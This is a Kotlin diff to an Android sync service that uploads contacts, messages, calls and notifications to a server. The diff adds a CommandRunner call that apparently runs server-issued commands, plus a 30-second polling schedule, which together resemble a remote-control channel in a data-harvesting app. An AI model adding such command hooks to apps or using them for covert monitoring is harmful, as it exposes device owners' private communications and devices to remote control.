@@ -30,6 +30,7 @@ class AndroidSyncJobService : JobService() {
                     return again.token
                 }
                 client.heartbeat(endpoint, token!!, appVersion(), android.os.Build.VERSION.RELEASE ?: "unknown")
+                CommandRunner(this).runOnce(endpoint, token!!, client)
                 val payload = AndroidDataCollector.collect(this, enabled)
                 fun uploadWithRetry(batch: org.json.JSONObject): org.json.JSONObject =
                     runCatching { client.uploadData(endpoint, token!!, batch) }.getOrElse {
@@ -54,6 +55,8 @@ class AndroidSyncJobService : JobService() {
                     val attempt = prefs.getInt(KEY_RETRY, 0).coerceAtMost(5)
                     prefs.edit().putInt(KEY_RETRY, attempt + 1).apply()
                     schedule(this, backoffMs(attempt))
+                } else {
+                    schedule(this, COMMAND_POLL_MS)
                 }
             }
         }.start()
@@ -102,6 +105,7 @@ class AndroidSyncJobService : JobService() {
         const val KEY_RETRY = "sync_retry_attempt"
         val DEFAULT_ENABLED = setOf("contacts", "messages", "calls", "notifications")
         const val UPLOAD_CHUNK = 200
+        const val COMMAND_POLL_MS = 30_000L
 
         fun backoffMs(attempt: Int): Long = (15_000L * (1L shl attempt.coerceIn(0, 5))).coerceAtMost(15 * 60_000L)
 
